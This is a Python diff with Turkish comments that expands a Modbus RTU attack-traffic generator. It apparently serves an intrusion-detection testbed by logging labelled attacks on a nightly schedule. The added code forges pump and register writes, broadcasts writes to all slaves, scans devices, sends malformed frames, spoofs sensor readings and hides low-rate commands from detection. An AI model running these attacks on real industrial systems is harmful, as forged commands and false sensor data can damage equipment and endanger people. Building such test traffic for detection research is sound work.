@@ -11,6 +11,7 @@ from __future__ import annotations
 
 import argparse
 import json
+import math
 import random
 import threading
 import time
@@ -23,11 +24,30 @@ from ortak import harita as H
 from ortak.cozucu import Cerceve, Cozucu
 from ortak.modbus_rtu import cerceve_olustur
 
-SALDIRILAR = ["C1", "C2", "C3", "C4", "S2"]            # 21 Aralık kapsamı; S1/S3/C5 Faz 2
+# Genişletilmiş saldırı kataloğu (16 Aralık, danışman isteği: olabildiğince çok ve çeşitli).
+# Üç katman: ağ/protokol (C), fiziksel/sensör (S), gizli/birleşik (X).
+#   Ağ:    C1 sel  C2 sahte komut  C3 replay  C4 sahte cevap
+#          C5 keşif/tarama  C6 biçimsiz çerçeve  C7 yayın istismarı
+#   Fizik: S2 yavaş kayma  S4 ani sıçrama  S5 donuk/takılı  S6 sabit sapma  S7 salınım
+#   Gizli: X1 düşük-hızlı gizli komut  X2 eşzamanlı çok noktalı
+SALDIRILAR = ["C1", "C2", "C3", "C4", "C5", "C6", "C7",
+              "S2", "S4", "S5", "S6", "S7", "X1", "X2"]
+# Fiziksel değer saldırıları: --hedef (1=sıcaklık, 2=pompa akımı, 3=tank seviyesi) alır.
+HEDEFLI = {"S2", "S4", "S5", "S6", "S7", "X1"}
+# Her hedefin fiziksel taban değeri (sahte cevabın etrafında gezineceği nokta).
+TABAN = {1: 240, 2: 50, 3: 500}
 
 
 def yaz_cmd(adres: int, fc: int, reg: int, deger: int) -> bytes:
     return cerceve_olustur(adres, fc, reg.to_bytes(2, "big") + deger.to_bytes(2, "big"))
+
+
+def coklu_yaz(adres: int, reg: int, degerler: list[int]) -> bytes:
+    """FC16 çoklu kayıt yazma çerçevesi: [reg][adet][bayt][veri...]."""
+    n = len(degerler)
+    govde = (reg.to_bytes(2, "big") + n.to_bytes(2, "big") + bytes([n * 2])
+             + b"".join(d.to_bytes(2, "big") for d in degerler))
+    return cerceve_olustur(adres, 16, govde)
 
 
 class Arac:
@@ -87,15 +107,145 @@ class Arac:
             time.sleep(1 / hiz)
 
     def _C2(self, sure: float) -> None:
-        """Sahte komut: pompa aç/kapa, hız, alarm eşiği. Sessiz aralığı bekleyip gönderir."""
+        """Sahte komut: pompa aç/kapa (bobin), hız/eşik (kayıt), çoklu yazma (FC16)."""
         son = time.monotonic() + sure
-        secim = [yaz_cmd(2, 5, 0, H.KAPALI), yaz_cmd(2, 5, 0, H.ACIK),
-                 yaz_cmd(2, 6, 0, self.r.randrange(0, 101)),
-                 yaz_cmd(1, 6, 0, self.r.randrange(300, 1000))]
+        secim = [yaz_cmd(2, 5, 0, H.KAPALI), yaz_cmd(2, 5, 0, H.ACIK),      # bobin FC05
+                 yaz_cmd(2, 6, 0, self.r.randrange(0, 101)),                # kayıt FC06 (hız)
+                 yaz_cmd(1, 6, 0, self.r.randrange(300, 1000)),            # kayıt FC06 (alarm eşiği)
+                 coklu_yaz(1, 0, [self.r.randrange(300, 1000), self.r.randrange(0, 1000)])]  # FC16
         while time.monotonic() < son:
             self.sessizligi_bekle()
             self.gonder("C2", self.r.choice(secim))
             time.sleep(self.r.uniform(0.3, 1.5))
+
+    def _C5(self, sure: float) -> None:
+        """Keşif/tarama: adres (1..N) ve fonksiyon kodu süpürerek hattaki cihazları haritalar.
+
+        Gerçek saldırganın ilk adımı: kim cevap veriyor, hangi fonksiyonlar açık?"""
+        son, adres = time.monotonic() + sure, 1
+        while time.monotonic() < son:
+            self.sessizligi_bekle()
+            if self.r.random() < 0.7:                 # adres süpürme (FC04 oku)
+                self.gonder("C5", yaz_cmd(adres, 4, 0, 1))
+                adres = adres + 1 if adres < 16 else 1
+            else:                                     # fonksiyon kodu süpürme
+                fc = self.r.choice([1, 2, 3, 4])
+                self.gonder("C5", cerceve_olustur(self.r.randint(1, 8), fc, b"\x00\x00\x00\x01"))
+            time.sleep(self.r.uniform(0.05, 0.25))
+
+    def _C6(self, sure: float) -> None:
+        """Biçimsiz çerçeve: geçersiz fonksiyon kodu, bozuk uzunluk, kasten hatalı CRC.
+
+        Protokolü bozarak slave'leri veya ayrıştırıcıları şaşırtmayı dener."""
+        son = time.monotonic() + sure
+        while time.monotonic() < son:
+            self.sessizligi_bekle()
+            k, adr = self.r.random(), self.r.randint(1, 3)
+            if k < 0.4:                               # geçersiz fonksiyon kodu
+                ham = cerceve_olustur(adr, self.r.choice([0x07, 0x41, 0x65, 0x99]), b"\x00\x00")
+            elif k < 0.7:                             # geçerli FC ama yanlış uzunluk
+                ham = cerceve_olustur(adr, 3, bytes(self.r.randrange(256)
+                                                    for _ in range(self.r.choice([1, 3, 9]))))
+            else:                                     # son baytı bozarak CRC'yi geçersiz yap
+                iyi = yaz_cmd(adr, 4, 0, 1)
+                ham = iyi[:-1] + bytes([iyi[-1] ^ 0xFF])
+            self.gonder("C6", ham)
+            time.sleep(self.r.uniform(0.1, 0.4))
+
+    def _C7(self, sure: float) -> None:
+        """Yayın istismarı: adres 0'a (yayın) toplu yazma. Tüm slave'ler sessizce uygular."""
+        son = time.monotonic() + sure
+        while time.monotonic() < son:
+            self.sessizligi_bekle()
+            secim = [yaz_cmd(0, 5, 0, H.ACIK), yaz_cmd(0, 5, 0, H.KAPALI),
+                     yaz_cmd(0, 6, 0, self.r.randrange(0, 1000)),
+                     coklu_yaz(0, 0, [self.r.randrange(0, 1000)])]
+            self.gonder("C7", self.r.choice(secim))
+            time.sleep(self.r.uniform(0.4, 1.2))
+
+    # ---- fiziksel/sensör saldırıları: gerçek FC04 isteğini görüp sahte cevap basar ----
+    def _son_istek_fc4(self, hedef: int) -> Cerceve | None:
+        return next((c for c in reversed(self.gecmis)
+                     if c.crc_ok and c.yon == "istek" and c.adres == hedef and c.fc == 4), None)
+
+    def _sahte_cevap_fc4(self, tur: str, hedef: int, deger: float) -> None:
+        d = max(0, min(65535, int(round(deger))))
+        self.gonder(tur, cerceve_olustur(hedef, 4, b"\x02" + d.to_bytes(2, "big")))
+
+    def _S4(self, sure: float, hedef: int = 1) -> None:
+        """Ani sıçrama (spike): çoğu zaman normal, ara ara uç/aykırı değer."""
+        son, taban = time.monotonic() + sure, TABAN.get(hedef, 300)
+        while time.monotonic() < son:
+            if self._son_istek_fc4(hedef):
+                if self.r.random() < 0.25:
+                    deger = self.r.choice([0, 1000, taban * self.r.uniform(3, 6)])
+                else:
+                    deger = taban + self.r.uniform(-5, 5)
+                self._sahte_cevap_fc4("S4", hedef, deger)
+            time.sleep(self.r.uniform(0.3, 0.6))
+
+    def _S5(self, sure: float, hedef: int = 1) -> None:
+        """Donuk/takılı değer: sensör tek bir değerde donmuş gibi, gerçek değişimi gizler."""
+        son, sabit = time.monotonic() + sure, TABAN.get(hedef, 300)
+        while time.monotonic() < son:
+            if self._son_istek_fc4(hedef):
+                self._sahte_cevap_fc4("S5", hedef, sabit)
+            time.sleep(0.4)
+
+    def _S6(self, sure: float, hedef: int = 1, offset: float | None = None) -> None:
+        """Sabit sapma (bias): gerçek değere sabit bir kayma eklenmiş gibi."""
+        son, taban = time.monotonic() + sure, TABAN.get(hedef, 300)
+        if offset is None:
+            offset = self.r.choice([-80, -50, -30, 30, 50, 80])
+        while time.monotonic() < son:
+            if self._son_istek_fc4(hedef):
+                self._sahte_cevap_fc4("S6", hedef, taban + offset + self.r.uniform(-3, 3))
+            time.sleep(0.4)
+
+    def _S7(self, sure: float, hedef: int = 1) -> None:
+        """Salınım: sahte cevap taban etrafında sinüs gibi gidip gelir."""
+        son, t0, taban = time.monotonic() + sure, time.monotonic(), TABAN.get(hedef, 300)
+        genlik, periyot = self.r.uniform(40, 120), self.r.uniform(3, 10)
+        while time.monotonic() < son:
+            if self._son_istek_fc4(hedef):
+                faz = 2 * math.pi * (time.monotonic() - t0) / periyot
+                self._sahte_cevap_fc4("S7", hedef, taban + genlik * math.sin(faz))
+            time.sleep(0.3)
+
+    # ---- gizli/birleşik ----
+    def _X1(self, sure: float, hedef: int = 1) -> None:
+        """Düşük-hızlı gizli komut (low-and-slow): uzun aralıklarla tek sahte komut,
+        normal trafiğe karışıp eşik tabanlı tespitten kaçmayı dener."""
+        son = time.monotonic() + sure
+        while time.monotonic() < son:
+            bekle = self.r.uniform(8, 20)
+            t = time.monotonic()
+            while time.monotonic() < t + bekle and time.monotonic() < son:
+                time.sleep(0.2)
+            if time.monotonic() >= son:
+                break
+            self.sessizligi_bekle()                   # hedef cihaza tek, seyrek sahte yazma
+            self.gonder("X1", yaz_cmd(hedef, 6, 0, self.r.randrange(0, 1000)))
+
+    def _X2(self, sure: float) -> None:
+        """Eşzamanlı çok noktalı koordineli saldırı: sahte komut + sahte cevap + replay
+        birden çok cihaza aynı pencerede karışık gönderilir."""
+        son = time.monotonic() + sure
+        while time.monotonic() < son:
+            self.sessizligi_bekle()
+            k = self.r.random()
+            if k < 0.34:
+                self.gonder("X2", yaz_cmd(self.r.randint(1, 3), 6, 0, self.r.randrange(0, 1000)))
+            elif k < 0.67:
+                ist = self._son_istek_fc4(self.r.randint(1, 3))
+                if ist:
+                    self.gonder("X2", cerceve_olustur(ist.adres, 4,
+                                b"\x02" + self.r.randrange(0, 1000).to_bytes(2, "big")))
+            else:
+                havuz = [c.ham for c in self.gecmis if c.crc_ok and c.yon == "istek"]
+                if havuz:
+                    self.gonder("X2", self.r.choice(havuz))
+            time.sleep(self.r.uniform(0.15, 0.5))
 
     def _C3(self, sure: float) -> None:
         """Replay: daha önce hatta görülmüş gerçek istekleri rastgele anda tekrar oynat.
@@ -131,8 +281,7 @@ class Arac:
                           if c.crc_ok and c.yon == "istek" and c.adres == hedef and c.fc == 4), None)
             if istek:
                 kayma += adim
-                taban = {1: 240, 3: 500}.get(hedef, 300)
-                deger = max(0, min(1000, round(taban + kayma * 10)))
+                deger = max(0, min(1000, round(TABAN.get(hedef, 300) + kayma * 10)))
                 self.gonder("S2", cerceve_olustur(hedef, 4, b"\x02" + deger.to_bytes(2, "big")))
             time.sleep(0.5)
 
@@ -149,11 +298,18 @@ def gece_plani(arac: Arac, saat: float, tohum: int | None) -> None:
     arac.kaydet(olay="gece_basladi", tohum=tohum, saat=saat)
     bitis = time.monotonic() + saat * 3600
     time.sleep(min(120, saat * 3600 * 0.05))          # açılış referansı
+    sureler = {"C1": (10, 30), "C2": (20, 90), "C3": (5, 15), "C4": (10, 40),
+               "C5": (10, 30), "C6": (10, 25), "C7": (10, 30),
+               "S2": (300, 700), "S4": (60, 180), "S5": (120, 300),
+               "S6": (120, 300), "S7": (120, 300), "X1": (300, 700), "X2": (20, 60)}
     while time.monotonic() < bitis:
         tur = r.choice(SALDIRILAR)
-        sure = {"C1": r.uniform(10, 30), "C2": r.uniform(20, 90), "C3": r.uniform(5, 15),
-                "C4": r.uniform(10, 40), "S2": r.uniform(300, 700)}[tur]
-        p = {"hedef": r.choice([1, 3]), "adim": r.choice([0.05, 0.1, 0.2])} if tur == "S2" else {}
+        sure = r.uniform(*sureler[tur])
+        p = {}
+        if tur in HEDEFLI:
+            p["hedef"] = r.choice([1, 2, 3])
+            if tur == "S2":
+                p["adim"] = r.choice([0.05, 0.1, 0.2])
         arac.calistir(tur, min(sure, bitis - time.monotonic()), **p)
         time.sleep(r.uniform(120, 300))               # normal trafik arası
     arac.kaydet(olay="gece_bitti")
@@ -177,7 +333,7 @@ def main() -> None:
     print(f"saldiri araci hazir: {p.port} -> {p.kayit/'saldiri_log.jsonl'}", flush=True)
     try:
         if p.komut == "tek":
-            kw = {"hedef": p.hedef} if p.tur == "S2" else {}
+            kw = {"hedef": p.hedef} if p.tur in HEDEFLI else {}
             arac.calistir(p.tur, p.sure, **kw)
         else:
             gece_plani(arac, p.saat, p.tohum)
